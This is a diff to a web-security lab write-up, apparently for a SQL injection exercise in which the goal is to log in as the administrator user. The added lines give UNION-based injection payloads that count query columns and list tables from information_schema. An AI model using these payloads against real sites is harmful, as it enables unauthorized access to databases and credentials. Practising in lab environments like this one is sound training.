@@ -4,6 +4,34 @@ The application has a login function, and the database contains a table that hol
 
 To solve the lab, log in as the administrator user.
 
+> Using the payload 'UNION+SELECT+NULL,NULL-- we were able to determine there are two columns
+
+![image](https://github.com/udayk01/Web-Security/assets/52235763/33d4a997-721d-493f-a246-222ec4a18ab8)
+
+> Now we listed the tables in the database using the query '+UNION+SELECT+table_name,NULL+FROM+information_schema.tables--
+
+![image](https://github.com/udayk01/Web-Security/assets/52235763/c3970970-2a04-4995-bf90-0b7295aad89c)
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 
 
